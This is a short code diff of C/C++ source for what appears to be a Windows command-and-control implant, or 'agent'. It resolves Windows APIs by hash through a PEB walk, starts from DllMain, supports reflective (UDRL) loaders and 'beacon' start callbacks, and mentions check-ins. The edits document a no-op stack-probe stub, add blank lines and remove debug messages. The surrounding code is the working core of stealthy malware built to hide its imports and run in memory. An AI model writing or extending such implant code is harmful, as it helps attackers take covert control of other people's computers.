@@ -62,8 +62,16 @@ extern "C" void* memcpy(void* dst, const void* src, size_t len) {
 }
 
 #ifdef __x86_64__
+// ___chkstk_ms: clang's prologue pairs this with `sub rsp, rax` and RAX
+// must hold the frame size on return. The no-op satisfies that contract
+// (RAX untouched). The OS faults stack pages in on demand for naturally
+// growing frames; a >4KB frame could jump the guard page, but no agent
+// function reaches that today (largest frames are ~2KB) - revisit with a
+// real probe if a big-frame function is ever added. A previous raw-asm
+// probe version broke the whole TU: file-scope __asm__ blocks with numeric
+// local labels interact badly with the -masm=intel code stream here
+// (proven live: harness path died at the first checkin send).
 extern "C" void ___chkstk_ms(void) {
-    // Minimal stack probe — the OS faults pages in on demand.
 }
 #endif
 
@@ -264,7 +272,11 @@ PVOID resolve_function(PVOID module, DWORD hash) {
     return NULL;
 }
 
+
 // ─── Resolve all Win32 APIs from PEB ───
+
+
+
 VOID resolve_apis(PINSTANCE inst) {
     inst->Modules.Kernel32 = resolve_module_peb(H_MODULE_KERNEL32);
     inst->Modules.Ntdll    = resolve_module_peb(H_MODULE_NTDLL);
@@ -547,7 +559,6 @@ VOID agent_init(PINSTANCE inst, HINSTANCE hDll) {
     }
 
     resolve_apis(inst);
-    DBG(inst, "[ES] APIs resolved");
     parse_config(inst, CONFIG_BYTES, sizeof(CONFIG_BYTES));
     DBG(inst, "[ES] Config parsed");
 
@@ -1389,7 +1400,6 @@ BOOL WINAPI DllMain(HINSTANCE hDll, DWORD dwReason, LPVOID lpReserved) {
 
         case DLL_PROCESS_ATTACH:
             agent_init(inst, hDll);
-            DBG(inst, "[ES] DLL_PROCESS_ATTACH done");
             // No pUserData => a plain LoadLibrary-style attach (not a UDRL):
             // run the agent on its own thread. UDRL loaders instead call us
             // back with DLL_BEACON_START and expect agent_main to block.
